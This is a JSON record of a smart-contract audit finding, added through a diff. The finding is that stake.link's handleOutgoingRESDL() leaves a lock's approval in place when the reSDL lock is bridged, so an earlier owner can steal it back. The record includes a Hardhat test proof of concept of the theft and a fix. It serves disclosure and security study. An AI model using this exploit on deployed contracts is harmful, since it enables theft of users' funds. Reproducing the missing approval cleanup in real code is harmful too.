@@ -1,0 +1,118 @@
+{
+  "assignment": {
+    "category": "cross_chain",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "cross_chain.incomplete_bridge_validation"
+    ],
+    "subcategory": "incomplete_bridge_validation"
+  },
+  "finding": {
+    "auditfirm_id": "20",
+    "auditfirms_auditfirm": {
+      "logo_square": "codehawks_square.png",
+      "name": "Codehawks"
+    },
+    "bookmarked": false,
+    "content": "### Relevant GitHub Links\n<a data-meta=\"codehawks-github-link\" href=\"https://github.com/Cyfrin/2023-12-stake-link/blob/main/contracts/core/sdlPool/SDLPoolPrimary.sol#L172-L199\">https://github.com/Cyfrin/2023-12-stake-link/blob/main/contracts/core/sdlPool/SDLPoolPrimary.sol#L172-L199</a>\n\n<a data-meta=\"codehawks-github-link\" href=\"https://github.com/Cyfrin/2023-12-stake-link/blob/main/contracts/core/sdlPool/SDLPoolSecondary.sol#L259-L281\">https://github.com/Cyfrin/2023-12-stake-link/blob/main/contracts/core/sdlPool/SDLPoolSecondary.sol#L259-L281</a>\n\n\n## Summary\nThe reSDL token approval is not deleted when the lock is bridged to an other chain\n\n## Vulnerability Details\nWhen a reSDL token is bridged to an other chain, the `handleOutgoingRESDL()` function is called to make the state changes into the `sdlPool` contract. The function executes the following:\n\n```\n    function handleOutgoingRESDL(\n        address _sender,\n        uint256 _lockId,\n        address _sdlReceiver\n    )\n        external\n        onlyCCIPController\n        onlyLockOwner(_lockId, _sender)\n        updateRewards(_sender)\n        updateRewards(ccipController)\n        returns (Lock memory)\n    {\n        Lock memory lock = locks[_lockId];\n\n        delete locks[_lockId].amount;\n        delete lockOwners[_lockId];\n        balances[_sender] -= 1;\n\n        uint256 totalAmount = lock.amount + lock.boostAmount;\n        effectiveBalances[_sender] -= totalAmount;\n        effectiveBalances[ccipController] += totalAmount;\n\n        sdlToken.safeTransfer(_sdlReceiver, lock.amount);\n\n        emit OutgoingRESDL(_sender, _lockId);\n\n        return lock;\n    }\n```\nAs we can see, it deletes the lock.amount of the lockId, removes the ownership of the lock and decrements the lock balance of the account that is bridging the lock.\nThe approval that the user had before bridging the reSDL lock will remain there and he can get benefited from it by stealing the NFT.\nConsider the following situation:\nA user knows that there is a victim that is willing to pay the underlying value for a reSDL lock ownership transfer. What the malicious user can do is set approval to move his lockId in all supported chains to an alt address that he owns. Then, he trades the underlying value for the reSDL ownership and the lock is transfered to the victim/buyer. If the buyer keeps the lock in this chain nothing happens, but if he bridges any of the other supported chains, the malicious user can use the approval of his alt account to steal the reSDL lock.\n\n#### Proof of Concept\nIt is written inside `resdl-token-bridge.test.ts` because it uses its setup\n```\n  it('PoC steal reSDL', async () => {\n    let lockId = 2\n\n    let thief = accounts[0]\n    let victim = accounts[1]\n\n    let thiefAccount2 = accounts[2]\n\n    let ts = (await ethers.provider.getBlock(await ethers.provider.getBlockNumber())).timestamp\n\n    // Thief approves an alt account that he controls to move his lock in the original chain\n    await sdlPool.approve(thiefAccount2, lockId)\n\n    assert.equal(await sdlPool.getApproved(2), thiefAccount2);\n\n    // Thief bridges the lock to an other chain but the approval is not deleted\n    await bridge.transferRESDL(77, victim, lockId, true, toEther(10), { value: toEther(10) })\n    let lastRequestMsg = await onRamp.getLastRequestMessage()\n    assert.deepEqual(\n      ethers.utils.defaultAbiCoder\n        .decode(\n          ['address', 'uint256', 'uint256', 'uint256', 'uint64', 'uint64', 'uint64'],\n          lastRequestMsg[1]\n        )\n        .map((d, i) => {\n          if (i == 0) return d\n          if (i > 1 && i < 4) return fromEther(d)\n          return d.toNumber()\n        }),\n      [victim, lockId, 1000, 1000, ts, 365 * 86400, 0]\n    )\n    assert.deepEqual(\n      lastRequestMsg[2].map((d) => [d.token, fromEther(d.amount)]),\n      [[sdlToken.address, 1000]]\n    )\n    assert.equal(lastRequestMsg[3], wrappedNative.address)\n    assert.equal(lastRequestMsg[4], '0x11')\n    await expect(sdlPool.ownerOf(lockId)).to.be.revertedWith('InvalidLockId()')\n\n    // The user that received the lock from bridging on the other chain decides to bridge the lock id\n    // back to the original chain\n    await offRamp\n      .connect(signers[6])\n      .executeSingleMessage(\n        ethers.utils.formatBytes32String('messageId'),\n        77,\n        ethers.utils.defaultAbiCoder.encode(\n          ['address', 'uint256', 'uint256', 'uint256', 'uint64', 'uint64', 'uint64'],\n          [victim, lockId, 1000, 1000, ts, 365 * 86400, 0]\n        ),\n        sdlPoolCCIPController.address,\n        [{ token: sdlToken.address, amount: toEther(25) }]\n      )\n\n\n    // Now the victim owns the reSDL lock on the original chain\n    assert.equal(await sdlPool.ownerOf(2), victim)\n\n    // However, this lockId has the approval that originally the thief set to his alt account and victim do not know that\n    assert.equal(await sdlPool.getApproved(2), thiefAccount2);\n\n    // Thief transfers back to his main account the reSDL via his alt account\n    await sdlPool\n      .connect(signers[2])\n      .transferFrom(victim, thief, lockId)\n\n    // Thief is now the owner of the reSDL\n    assert.equal(await sdlPool.ownerOf(2), thief)\n  })\n```\n\n## Impact\nHigh, possibility to steal funds\n\n## Tools Used\nManual review\n\n## Recommendations\nWhen bridging a lock between chains, the lock approval should be deleted.\n\n```diff\n     function handleOutgoingRESDL(\n         address _sender,\n         uint256 _lockId,\n         address _sdlReceiver\n     )\n         external\n         onlyCCIPController\n         onlyLockOwner(_lockId, _sender)\n         updateRewards(_sender)\n         updateRewards(ccipController)\n         returns (Lock memory)\n     {\n         Lock memory lock = locks[_lockId];\n \n         delete locks[_lockId].amount;\n         delete lockOwners[_lockId];\n         balances[_sender] -= 1;\n+        delete tokenApprovals[_lockId];\n\n         uint256 totalAmount = lock.amount + lock.boostAmount;\n         effectiveBalances[_sender] -= totalAmount;\n         effectiveBalances[ccipController] += totalAmount;\n\n         sdlToken.safeTransfer(_sdlReceiver, lock.amount);\n\n         emit OutgoingRESDL(_sender, _lockId);\n\n         return lock;\n     }\n```",
+    "contest_id": "clqf7mgla0001yeyfah59c674",
+    "contest_link": "https://www.codehawks.com/contests/clqf7mgla0001yeyfah59c674",
+    "contest_prize_txt": "27500 USDC",
+    "finders_count": 11,
+    "firm_logo_square": "codehawks_square.png",
+    "firm_name": "Codehawks",
+    "general_score": 2.5,
+    "github_link": "https://github.com/Cyfrin/2023-12-stake-link",
+    "id": "29738",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "innertia"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xbepresent"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "toshii"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ElHaj"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xdraiakoo"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "spacelord47"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "alexfilippov314"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rvierdiiev"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Cheems"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "juan"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xTheBlackPanther"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Approve"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Cross Chain"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "1230",
+    "protocol_name": "stake.link",
+    "protocols_protocol": {
+      "name": "stake.link",
+      "protocols_protocolcategoryscore": []
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "a-user-can-steal-an-already-transfered-and-bridged-resdl-lock-because-of-approval-codehawks-stakelink-git",
+    "source_link": "",
+    "sponsor_link": "",
+    "sponsor_name": "stake.link",
+    "summary": "\nA user can currently steal an already transferred and bridged reSDL lock due to a bug in the approval process. This poses a high risk as it allows for the possibility of stealing funds. The vulnerability lies in the `handleOutgoingRESDL()` function, which does not delete the approval when a reSDL token is bridged to another chain. This means that a malicious user can set an approval to move their lock to an alternative account and then trade the ownership to a victim. If the victim bridges the lock to another chain, the malicious user can use the approval to steal the reSDL lock. A proof of concept has been provided in the report to demonstrate this vulnerability. To fix this issue, the approval should be deleted when a lock is bridged between chains.",
+    "title": "A user can steal an already transfered and bridged reSDL lock because of approval"
+  }
+}
